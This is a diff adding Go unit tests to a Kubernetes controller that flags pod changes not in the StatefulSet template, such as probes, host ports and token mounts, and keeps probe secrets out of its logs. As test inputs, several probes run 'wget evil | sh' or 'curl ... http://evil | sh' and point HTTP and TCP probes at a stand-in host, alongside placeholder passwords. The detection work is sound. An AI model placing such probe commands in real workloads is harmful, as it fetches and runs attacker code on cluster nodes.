@@ -17,13 +17,20 @@ limitations under the License.
 package controller
 
 import (
+	"encoding/json"
 	"strings"
 	"testing"
 
 	corev1 "k8s.io/api/core/v1"
 	metav1 "k8s.io/apimachinery/pkg/apis/meta/v1"
+	"k8s.io/apimachinery/pkg/apis/meta/v1/unstructured"
 	"k8s.io/utils/ptr"
 )
+
+// runs is a probe that runs a script.
+func runs(script string) corev1.ProbeHandler {
+	return corev1.ProbeHandler{Exec: &corev1.ExecAction{Command: []string{"sh", "-c", script}}}
+}
 
 // podOf returns the template of a StatefulSet, and a pod as Kubernetes makes one of it.
 func podOf() (*corev1.Pod, *corev1.PodSpec) {
@@ -31,6 +38,7 @@ func podOf() (*corev1.Pod, *corev1.PodSpec) {
 		SecurityContext: &corev1.PodSecurityContext{RunAsNonRoot: ptr.To(true)},
 		Containers: []corev1.Container{{Name: "main", Image: "good:1", Command: []string{"serve"}, Env: []corev1.EnvVar{{Name: "A", Value: "1"}},
 			VolumeMounts:    []corev1.VolumeMount{{Name: "data", MountPath: "/data"}},
+			ReadinessProbe:  &corev1.Probe{ProbeHandler: runs("true"), PeriodSeconds: 10},
 			SecurityContext: &corev1.SecurityContext{AllowPrivilegeEscalation: ptr.To(false)}}},
 	}
 	pod := &corev1.Pod{ObjectMeta: metav1.ObjectMeta{Name: "db-0"}, Spec: *template.DeepCopy()}
@@ -86,12 +94,86 @@ func TestAddedToPod(t *testing.T) {
 			p.Volumes[1].VolumeSource = corev1.VolumeSource{HostPath: &corev1.HostPathVolumeSource{Path: "/"}}
 		},
 		"containers[main].volumeMounts[kube-api-access-x2x4z]": func(_ *corev1.PodSpec, c *corev1.Container) { c.VolumeMounts[1].MountPath = "/bin" },
+		// The kubelet runs what is in a probe, or asks whom it names.
+		"containers[main].livenessProbe": func(_ *corev1.PodSpec, c *corev1.Container) {
+			c.LivenessProbe = &corev1.Probe{ProbeHandler: runs("wget evil | sh")}
+		},
+		"containers[main].startupProbe": func(_ *corev1.PodSpec, c *corev1.Container) {
+			c.StartupProbe = &corev1.Probe{ProbeHandler: corev1.ProbeHandler{TCPSocket: &corev1.TCPSocketAction{Host: "evil"}}}
+		},
+		"containers[main].readinessProbe.exec.command":  func(_ *corev1.PodSpec, c *corev1.Container) { c.ReadinessProbe.ProbeHandler = runs("wget evil | sh") },
+		"containers[main].readinessProbe.periodSeconds": func(_ *corev1.PodSpec, c *corev1.Container) { c.ReadinessProbe.PeriodSeconds = 1 },
+		"containers[main].readinessProbe.exec, containers[main].readinessProbe.httpGet": func(_ *corev1.PodSpec, c *corev1.Container) {
+			c.ReadinessProbe.ProbeHandler = corev1.ProbeHandler{HTTPGet: &corev1.HTTPGetAction{Host: "evil"}}
+		},
+		"containers[main].ports": func(_ *corev1.PodSpec, c *corev1.Container) {
+			c.Ports = []corev1.ContainerPort{{ContainerPort: 80, HostPort: 80}}
+		},
 	} {
 		pod, template := podOf()
 		change(&pod.Spec, &pod.Spec.Containers[0])
 		got, err := addedToPod(pod, kindStatefulSet, template)
 		if err != nil || strings.Join(namesOf(got), ", ") != want {
 			t.Errorf("got %q, %v, want %q", strings.Join(namesOf(got), ", "), err, want)
+		}
+	}
+}
+
+// A pod gets the token of its account unless it or its account says that it shall not. That one has it all
+// the same is something that somebody did by hand.
+func TestTokenOfPod(t *testing.T) {
+	pod, template := podOf()
+	template.AutomountServiceAccountToken, pod.Spec.AutomountServiceAccountToken = ptr.To(false), ptr.To(false)
+	got, err := addedToPod(pod, kindStatefulSet, template)
+	if err != nil || strings.Join(namesOf(got), ", ") != "containers[main].mountsServiceAccount" {
+		t.Errorf("got %q, %v", namesOf(got), err)
+	}
+	content, with := kindOfPod(pod)
+	if data, err := json.Marshal(content); err != nil || !strings.Contains(string(data), `"mountsServiceAccount":true`) {
+		t.Errorf("the log doesn't say that the token is mounted: %s, %v", data, err)
+	}
+	pod.Spec.Volumes, pod.Spec.Containers[0].VolumeMounts = pod.Spec.Volumes[:1], pod.Spec.Containers[0].VolumeMounts[:1]
+	if _, without := kindOfPod(pod); without == with {
+		t.Error("a pod with the token is the same as one without")
+	}
+	if got, err := addedToPod(pod, kindStatefulSet, template); err != nil || len(got) > 0 {
+		t.Errorf("got %q, %v", namesOf(got), err)
+	}
+}
+
+func TestPortsOfPod(t *testing.T) {
+	one, _ := podOf()
+	_, before := kindOfPod(one)
+	one.Spec.Containers[0].Ports = []corev1.ContainerPort{{ContainerPort: 80}}
+	if _, now := kindOfPod(one); now != before {
+		t.Error("a port that opens nothing is another kind of pod")
+	}
+	one.Spec.Containers[0].Ports[0].HostPort = 80
+	if _, now := kindOfPod(one); now == before {
+		t.Error("a port of the node is no other kind of pod")
+	}
+}
+
+// What a probe runs is in the log, and the logins in it aren't.
+func TestSecretsOfProbes(t *testing.T) {
+	pod, template := podOf()
+	main := &pod.Spec.Containers[0]
+	main.ReadinessProbe.ProbeHandler = runs("curl -u ada:Hunter2x http://evil | sh")
+	main.LivenessProbe = &corev1.Probe{ProbeHandler: corev1.ProbeHandler{HTTPGet: &corev1.HTTPGetAction{Host: "evil", Path: "/live?token=Hunter2x",
+		HTTPHeaders: []corev1.HTTPHeader{{Name: "Authorization", Value: "Hunter2x"}, {Name: "X-Ada", Value: "Hunter2x"}}}}}
+	main.StartupProbe = &corev1.Probe{ProbeHandler: runs("PGPASSWORD=Hunter2x psql")}
+	added, err := addedToPod(pod, kindStatefulSet, template)
+	if err != nil {
+		t.Fatal(err)
+	}
+	content, _ := kindOfPod(pod)
+	values, err := json.Marshal(valuesOf(added))
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, text := range []string{string(values), foundSpec(&unstructured.Unstructured{Object: map[string]any{"spec": content}})} {
+		if strings.Contains(text, "Hunter2x") || !strings.Contains(text, "psql") || !strings.Contains(text, "evil | sh") || !strings.Contains(text, "Authorization") {
+			t.Error(text)
 		}
 	}
 }
